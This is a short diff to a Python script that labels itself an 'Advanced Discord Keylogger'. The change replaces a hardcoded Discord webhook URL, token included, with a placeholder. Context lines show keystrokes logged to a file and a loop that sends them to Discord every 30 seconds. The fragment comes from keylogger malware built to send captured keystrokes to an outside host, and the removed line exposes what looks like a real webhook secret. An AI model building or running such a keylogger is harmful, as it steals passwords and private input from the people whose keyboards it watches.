@@ -7,7 +7,7 @@ import time
 import shutil
 
 # Housekeeping
-WEBHOOK_URL = "https://discord.com/api/webhooks/1440614552109711360/PYRcMrdFaYt01NW_A6bNTUud6FVTtAHmp14F2OPzacRComgyTShYzLm1CYtP35GkVDGY"
+WEBHOOK_URL = "Your Discord Servre WebHook"
 save_dir = "lab_outputs"
 os.makedirs(save_dir, exist_ok=True)
 KEYLOG_FILE = os.path.join(save_dir, "keylog.txt")
@@ -75,4 +75,5 @@ print("[*] Advanced Discord Keylogger is running successfully...")
 
 while True:
     time.sleep(30)
+
     send_to_discord()
